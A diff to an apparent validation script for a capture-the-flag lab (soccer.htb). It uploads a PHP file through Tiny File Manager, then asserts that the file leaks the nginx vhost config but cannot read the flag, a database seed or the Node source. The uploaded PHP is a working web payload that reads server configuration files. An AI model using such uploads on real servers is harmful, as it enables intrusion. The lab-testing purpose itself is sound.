@@ -82,14 +82,14 @@ assert any(cookie.name == 'filemanager' for cookie in jar)
 
 print('[3/9] Native Tiny File Manager multipart upload')
 name = 'review_' + uuid.uuid4().hex[:8] + '.php'
-php = "<?php header('Content-Type: text/plain'); echo file_get_contents('/etc/nginx/conf.d/soccer.conf'); echo '\\nFLAG_FILE='.(is_readable('/home/player/user.txt')?'READABLE':'UNREADABLE'); echo '\\nNODE_SOURCE='.(is_readable('/opt/soccer/server.js')?'READABLE':'UNREADABLE'); ?>"
+php = "<?php header('Content-Type: text/plain'); echo file_get_contents('/etc/nginx/conf.d/soccer.conf'); echo '\\nFLAG_FILE='.(is_file('/home/player/user.txt')?'PRESENT':'ABSENT'); echo '\\nDB_SEED='.(is_readable('/opt/soccer/init.sql')?'READABLE':'UNREADABLE'); echo '\\nNODE_SOURCE='.(is_readable('/opt/soccer/server.js')?'READABLE':'UNREADABLE'); ?>"
 status, response = upload_php(name, php)
 assert status == 200 and 'success' in response.lower(), response[:500]
 
 print('[4/9] PHP foothold reads real nginx vhost config, not the goal')
 _, leaked = get('/tiny/uploads/' + name)
 assert 'soc-player.soccer.htb' in leaked and '127.0.0.1:3000' in leaked, leaked
-assert 'FLAG_FILE=UNREADABLE' in leaked and 'NODE_SOURCE=UNREADABLE' in leaked
+assert 'FLAG_FILE=ABSENT' in leaked and 'DB_SEED=UNREADABLE' in leaked and 'NODE_SOURCE=UNREADABLE' in leaked
 
 print('[5/9] HTTP vhost and ticket application')
 _, page = get('/check', host='soc-player.soccer.htb')
